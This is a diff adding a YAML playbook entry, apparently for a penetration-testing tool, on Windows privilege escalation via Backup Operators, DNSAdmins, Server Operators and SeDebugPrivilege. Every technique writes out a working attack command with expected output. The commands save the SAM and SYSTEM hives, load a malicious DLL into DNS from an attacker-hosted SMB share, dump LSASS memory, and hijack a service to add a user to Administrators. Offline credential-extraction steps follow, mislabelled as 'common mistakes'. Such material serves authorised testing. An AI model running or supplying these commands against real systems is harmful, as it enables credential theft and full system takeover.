@@ -1,0 +1,64 @@
+id: win-priv-groups
+title: Windows Privileged Groups & Token Exploitation
+category: privesc
+description: 'Methodology for escalating privileges via specialized Windows built-in groups and user rights: Backup Operators, DNSAdmins, Server Operators, Print Operators, and SeDebugPrivilege.'
+triggers: {}
+tags:
+  - windows
+  - privesc
+  - backup-operators
+  - dnsadmins
+  - sedebug
+  - tokens
+techniques:
+  - id: win-backup-operators-sam
+    title: Backup Operators / SeBackupPrivilege SAM & SYSTEM Dump
+    phase: exploitation
+    purpose: Abuse `SeBackupPrivilege` / `Backup Operators` group membership to read locked registry hives (SAM, SYSTEM) or copy `ntds.dit` without administrative locks.
+    commands:
+      - cmd: reg save HKLM\SAM C:\Windows\Temp\sam.hive /y && reg save HKLM\SYSTEM C:\Windows\Temp\system.hive /y
+    expectedOutput:
+      - The operation completed successfully.
+    commonMistakes:
+      - Download `sam.hive` and `system.hive` to Kali and dump with `impacket-secretsdump -sam sam.hive -system system.hive LOCAL`.
+    references:
+      - https://lolbas-project.github.io/
+  - id: win-dnsadmins-dll
+    title: DNSAdmins Group ServerLevelPluginDll Injection
+    phase: exploitation
+    purpose: If member of `DNSAdmins` group, configure the Microsoft DNS Server service to load a malicious plugin DLL from your SMB share and restart DNS as SYSTEM.
+    commands:
+      - cmd: dnscmd.exe {{TARGET}} /config /serverlevelplugindll \\{{LHOST|10.10.14.2}}\share\plugin.dll && sc.exe \\{{TARGET}} stop DNS && sc.exe \\{{TARGET}} start DNS
+    expectedOutput:
+      - Registry property serverlevelplugindll successfully reset.
+      - 'SERVICE_NAME: DNS | STATE: RUNNING'
+    commonMistakes:
+      - Host payload DLL on an unauthenticated SMB share (e.g. `impacket-smbserver share /tmp -smb2support`).
+    references:
+      - https://lolbas-project.github.io/
+  - id: win-sedebug-lsass
+    title: SeDebugPrivilege Direct LSASS Memory Dump
+    phase: exploitation
+    purpose: Use `SeDebugPrivilege` to attach to the `lsass.exe` process and dump its memory for offline plaintext password and NTLM extraction.
+    commands:
+      - cmd: procdump64.exe -accepteula -ma lsass.exe C:\Windows\Temp\lsass.dmp
+    expectedOutput:
+      - '[+] Dumping process 648 (lsass.exe)...'
+      - '[+] Dump count reached: Dump 1 complete.'
+    commonMistakes:
+      - On Kali, parse the dump with `pypykatz lsa minidump lsass.dmp`.
+    references:
+      - https://lolbas-project.github.io/
+  - id: win-server-operators-service
+    title: Server Operators Service Reconfiguration
+    phase: exploitation
+    purpose: Members of `Server Operators` can modify and restart system services; reconfigure a service `binPath` to add your user to Local Administrators.
+    commands:
+      - cmd: sc.exe config AppReadiness binPath= "cmd.exe /c net localgroup Administrators {{USERNAME}} /add" && sc.exe start AppReadiness
+    expectedOutput:
+      - '[SC] ChangeServiceConfig SUCCESS'
+      - '[SC] StartService SUCCESS'
+    commonMistakes:
+      - Put spaces after `binPath=` (e.g. `binPath= "..."`).
+    references:
+      - https://lolbas-project.github.io/
